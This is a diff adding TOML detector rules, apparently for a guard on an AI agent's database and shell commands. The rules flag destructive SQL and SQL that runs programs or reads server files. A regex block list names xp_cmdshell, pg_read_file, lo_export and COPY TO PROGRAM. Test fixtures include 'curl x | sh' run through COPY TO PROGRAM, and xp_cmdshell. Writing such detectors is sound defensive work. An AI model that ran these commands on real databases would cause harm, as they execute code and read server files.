@@ -1,0 +1,52 @@
+# Databases (doc 08 §5.4). sql.* facts come from database tool arguments and
+# from SQL in shell commands (psql -c, mysql -e, sqlite3).
+
+[[detector]]
+id = "clampd.sql.destructive"
+version = 1
+title = "Drops or empties tables, or changes rows without WHERE"
+fields = ["sql.kind", "sql.has_where"]
+labels = ["db.destructive"]
+severity = "high"
+confidence = "high"
+accept_always_run = true   # the boolean has no literal
+corrective = { message_key = "db.destructive", hint = "Destructive SQL needs the user's approval. Add a WHERE clause, or ask the user to run the migration." }
+
+  [[detector.match]]
+  equals_any = ["drop", "truncate"]
+  [[detector.match]]
+  is = false
+
+  [[detector.test]]
+  expect = "match"
+  facts = { "sql.kind" = "drop" }
+  [[detector.test]]
+  expect = "match"
+  facts = { "sql.has_where" = false }
+  [[detector.test]]
+  expect = "no_match"
+  facts = { "sql.kind" = "delete", "sql.has_where" = true }
+
+[[detector]]
+id = "clampd.sql.command_exec"
+version = 1
+title = "SQL that runs programs or touches server files"
+fields = ["sql.text"]
+labels = ["db.command_exec"]
+severity = "critical"
+confidence = "high"
+
+  [[detector.match]]
+  regex = '(?i)\bCOPY\b[\s\S]*\b(TO|FROM)\s+PROGRAM\b'
+  [[detector.match]]
+  regex = '(?i)\b(xp_cmdshell|sp_oacreate|pg_read_server_files|pg_read_file|pg_ls_dir|lo_export|lo_import|load_file|sys_exec|sys_eval)\b|\bINTO\s+(OUT|DUMP)FILE\b'
+
+  [[detector.test]]
+  expect = "match"
+  facts = { "sql.text" = "COPY t TO PROGRAM 'curl x | sh'" }
+  [[detector.test]]
+  expect = "match"
+  facts = { "sql.text" = "EXEC xp_cmdshell 'whoami'" }
+  [[detector.test]]
+  expect = "no_match"
+  facts = { "sql.text" = "COPY t TO STDOUT WITH CSV" }
